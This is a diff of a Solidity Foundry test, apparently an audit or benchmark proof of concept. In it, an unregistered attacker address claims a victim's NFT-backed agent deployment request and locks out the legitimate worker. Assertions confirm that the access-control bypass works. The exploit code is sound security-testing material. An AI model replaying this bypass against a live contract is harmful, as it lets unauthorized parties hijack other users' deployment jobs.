@@ -1,51 +1,69 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
+import "../MockERC721.sol";
 
 contract Exploit_149_L06_r1 is ExhibitHarness {
+    MockERC721 private nft;
+    address private victim = address(0xB0B);
+    address private attacker = address(0xA77AC);
+
+    bytes32 private projectA;
+    bytes32 private projectB;
+    bytes32 private reqA;
+    bytes32 private reqB;
+
+    string private constant BASE64 = "base64Proposal";
+    string private constant URL = "serverURL";
+
+    function _setupRequests() private {
+        nft = new MockERC721();
+        blueprint.setNFTContractAddress(address(nft));
+
+        nft.mint(victim, 1);
+        nft.mint(victim, 2);
+
+        projectA = keccak256(abi.encodePacked("projectA"));
+        projectB = keccak256(abi.encodePacked("projectB"));
+
+        vm.startPrank(victim);
+        reqA = blueprint.createAgentWithNFT(projectA, BASE64, address(0), URL, 1);
+        reqB = blueprint.createAgentWithNFT(projectB, BASE64, address(0), URL, 2);
+        vm.stopPrank();
+    }
+
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _setupRequests();
 
-        address user = address(0xB0B);
-        address attacker = address(0xA77AC);
-        address legitWorker = workerAddress;
+        assertEq(blueprint.getWorkerPublicKey(attacker).length, 0, "attacker should be unregistered");
 
-        // Register a legitimate worker.
-        vm.prank(legitWorker);
-        blueprint.setWorkerPublicKey(hex"1234");
-
-        // Create two fresh deployment requests as a normal user.
-        bytes32 pid1 = bytes32(uint256(0x1001));
-        bytes32 pid2 = bytes32(uint256(0x1002));
-
-        vm.startPrank(user);
-        bytes32 rid1 = blueprint.createProjectIDAndDeploymentRequest(pid1, "proposal1", "https://example.com");
-        bytes32 rid2 = blueprint.createProjectIDAndDeploymentRequest(pid2, "proposal2", "https://example.com");
-        vm.stopPrank();
-
-        // Before attack: legitimate worker can claim a fresh request.
-        vm.prank(legitWorker);
+        vm.prank(workerAddress);
         bool okBefore = _probe(
             "workerSubmitDeploymentRequest",
             address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid1, rid1)
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projectA, reqA)
         );
-        assertTrue(okBefore, "legit worker could not claim before attack");
+        assertTrue(okBefore, "worker should claim fresh request before attack");
 
-        // Attack: unregistered attacker claims the second request at zero cost.
         vm.prank(attacker);
-        blueprint.submitDeploymentRequest(pid2, rid2);
+        bool bypassed = _bypass(
+            "unregisteredWorkerClaimsDeploymentRequest",
+            address(blueprint),
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projectB, reqB)
+        );
+        assertTrue(bypassed, "bypass failed");
 
-        (, address assigned) = blueprint.requestDeploymentStatus(rid2);
-        assertEq(assigned, attacker, "attacker was not assigned as worker");
+        (, address deployWorkerAddr) = blueprint.requestDeploymentStatus(reqB);
+        assertEq(deployWorkerAddr, attacker, "attacker should be assigned worker");
 
-        // After attack: legitimate worker cannot claim the fresh request.
-        vm.prank(legitWorker);
+        vm.prank(workerAddress);
         bool okAfter = _probe(
             "workerSubmitDeploymentRequest",
             address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid2, rid2)
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projectB, reqB)
         );
-        assertFalse(okAfter, "legit worker still able to claim attacked request");
+        assertFalse(okAfter, "worker should be blocked after attacker claim");
     }
 }
